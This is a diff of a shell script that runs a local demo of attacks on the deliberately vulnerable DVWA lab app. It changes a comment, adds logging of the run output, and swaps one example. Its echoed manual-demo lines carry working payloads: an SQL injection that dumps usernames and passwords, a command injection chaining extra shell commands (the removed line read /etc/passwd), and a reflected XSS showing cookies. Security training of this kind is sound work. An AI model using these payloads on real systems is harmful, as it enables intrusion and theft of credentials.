@@ -5,7 +5,7 @@
 #   2. Command Injection        (dvwa docs: "Command Injection", low security)
 #   3. Reflected XSS            (dvwa docs: "Reflected XSS", low security)
 #
-# Everything is unscoped curl against 127.0.0.1:30080 (the cluster NodePort),
+# Everything is plain curl against 127.0.0.1:30080 (the cluster NodePort),
 # so the whole demo runs from a terminal and can be replayed live.
 #
 # Usage: ./demo/attacks.sh            (BASE=http://127.0.0.1:30080 by default)
@@ -16,6 +16,8 @@ JAR="$(mktemp)"
 EVIDENCE="demo/evidence"
 mkdir -p "$EVIDENCE"
 trap 'rm -f "$JAR"' EXIT
+# Keep a plain-text copy of this run next to the raw responses.
+exec > >(tee "$EVIDENCE/run-output.txt") 2>&1
 
 # ---- helpers ---------------------------------------------------------------
 # DVWA puts a CSRF token in every form: name='user_token' value='<hex>'
@@ -110,5 +112,5 @@ ok "Done. Raw responses saved in $EVIDENCE/"
 echo
 echo "Manual browser demo: $BASE  ->  login admin/password  ->  DVWA Security: low"
 echo "  SQL Injection      /vulnerabilities/sqli/   id = 1' UNION SELECT user,password FROM users #"
-echo "  Command Injection  /vulnerabilities/exec/   ip = 127.0.0.1; cat /etc/passwd"
+echo "  Command Injection  /vulnerabilities/exec/   ip = 127.0.0.1; id; uname -a"
 echo "  Reflected XSS      /vulnerabilities/xss_r/  name = <script>alert(document.cookie)</script>"
